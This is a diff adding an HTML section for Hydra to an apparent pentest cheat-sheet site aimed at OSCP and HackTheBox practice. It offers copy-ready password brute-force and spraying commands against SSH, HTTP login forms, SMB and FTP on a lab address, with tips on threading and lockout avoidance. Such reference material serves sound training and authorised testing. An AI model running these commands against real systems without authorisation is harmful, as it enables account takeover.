@@ -1,0 +1,32 @@
+<section class="tool-section" id="hydra" data-category="Exploitation">
+  <div class="section-header">
+    <div class="section-icon">🐍</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Exploitation & Password Attacks</div>
+      <h1 class="section-title">Hydra</h1>
+      <div class="section-desc">Fast and flexible online password brute-forcing tool supporting 50+ protocols including SSH, FTP, HTTP, SMB, RDP, and more.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span><span class="badge badge-htb">HTB</span></div>
+    </div>
+  </div>
+  <div class="card-grid">
+    <div class="cmd-card" data-cmd="hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.10" data-desc="SSH brute force">
+      <div class="cmd-card-header"><span class="cmd-label">SSH Brute Force</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.10')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.10</div><div class="cmd-desc"><code>-l</code> single username, <code>-P</code> password list. Use <code>-L</code> for username list. SSH may throttle — add <code>-t 4</code> to limit threads.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="hydra -l admin -P rockyou.txt 10.10.10.10 http-post-form '/login:user=^USER^&pass=^PASS^:Invalid credentials' -t 30" data-desc="HTTP POST form brute force">
+      <div class="cmd-card-header"><span class="cmd-label">⭐ HTTP POST Form Brute</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"hydra -l admin -P rockyou.txt 10.10.10.10 http-post-form '/login:user=^USER^&pass=^PASS^:Invalid credentials' -t 30\")">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">hydra -l admin -P rockyou.txt 10.10.10.10 \
+  http-post-form \
+  '/login:user=^USER^&pass=^PASS^:Invalid credentials' \
+  -t 30</div><div class="cmd-desc">Format: <code>/path:POST_data:failure_string</code>. The failure string must match text from a FAILED login response. Use Burp to capture the exact POST data.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="hydra -L users.txt -P passwords.txt 10.10.10.10 smb -t 1 -W 5" data-desc="SMB credential spraying">
+      <div class="cmd-card-header"><span class="cmd-label">SMB Spray</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'hydra -L users.txt -P passwords.txt 10.10.10.10 smb -t 1 -W 5')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">hydra -L users.txt -P passwords.txt 10.10.10.10 smb -t 1 -W 5</div><div class="cmd-desc">SMB spray. <code>-t 1</code> single thread (avoids lockout), <code>-W 5</code> wait 5s between attempts. Check domain password policy first!</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="hydra -l user -P rockyou.txt ftp://10.10.10.10 -t 20 -V" data-desc="FTP brute force">
+      <div class="cmd-card-header"><span class="cmd-label">FTP Brute Force</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'hydra -l user -P rockyou.txt ftp://10.10.10.10 -t 20 -V')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">hydra -l user -P rockyou.txt ftp://10.10.10.10 -t 20 -V</div><div class="cmd-desc">FTP brute force. <code>-V</code> verbose — shows each attempt. Hydra also supports: rdp, vnc, telnet, mysql, mssql, postgresql, ldap, smtp, pop3, imap.</div></div>
+    </div>
+  </div>
+</section>
